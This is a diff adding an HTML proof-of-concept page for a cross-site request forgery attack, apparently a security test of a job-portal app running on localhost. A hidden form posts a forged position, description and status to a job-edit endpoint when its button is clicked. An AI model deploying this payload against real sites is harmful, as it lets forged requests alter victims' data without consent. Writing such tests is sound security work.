@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>CSRF Attack - Edit Job</title>
+</head>
+<body>
+    <h3>CSRF Attack - Edit Job</h3>
+
+    <form id="csrfEditJobForm" 
+          action="http://localhost:8080/company/jobs/100003/edit" 
+          method="POST" 
+          enctype="multipart/form-data">
+        
+        <!-- Fake position -->
+        <input type="hidden" name="position" value="CSRF Attack Position">
+
+        <!-- Fake description -->
+        <input type="hidden" name="description" value="<p>This job description was modified by CSRF!</p>">
+
+        <!-- Open/Close Job -->
+        <input type="hidden" name="is-open" value="1">
+
+        <!-- Job Type -->
+        <input type="hidden" name="job-type" value="internship">
+
+        <!-- Location Type -->
+        <input type="hidden" name="location-type" value="remote">
+
+        <!-- Attachments di-skip karena butuh manual file upload -->
+
+    </form>
+
+    <button id="csrfButton">
+        Attack Edit Job
+    </button>
+
+    <script>
+        document.getElementById('csrfButton').addEventListener('click', function() {
+            document.getElementById('csrfEditJobForm').submit();
+        });
+    </script>
+
+</body>
+</html>
